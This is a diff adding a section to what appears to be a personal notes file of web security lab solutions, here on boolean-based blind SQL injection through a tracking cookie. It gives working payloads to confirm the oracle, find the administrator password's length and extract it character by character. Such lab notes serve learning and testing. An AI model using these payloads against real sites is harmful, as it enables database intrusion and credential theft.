@@ -82,6 +82,29 @@ Dump credentials:
 
 ---
 
+### Blind SQL injection with conditional responses
+
+**Methodology:** Boolean-based blind SQLi in the `TrackingId` cookie — a true condition returns "Welcome back", false doesn't. Confirm the oracle, find the password length, then extract it char-by-char with `SUBSTRING()` + Intruder.
+
+**Payload(s):**
+
+Boolean oracle (true shows "Welcome back", false doesn't):
+```
+TrackingId=xyz' AND '1'='1
+```
+
+Password length (increase >1, >2, ... until false → 20):
+```
+TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)='a
+```
+
+Char-by-char with Intruder:
+```
+TrackingId=xyz' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='§a§
+```
+
+---
+
 ## Path traversal
 
 ### File path traversal, traversal sequences blocked with absolute path bypass
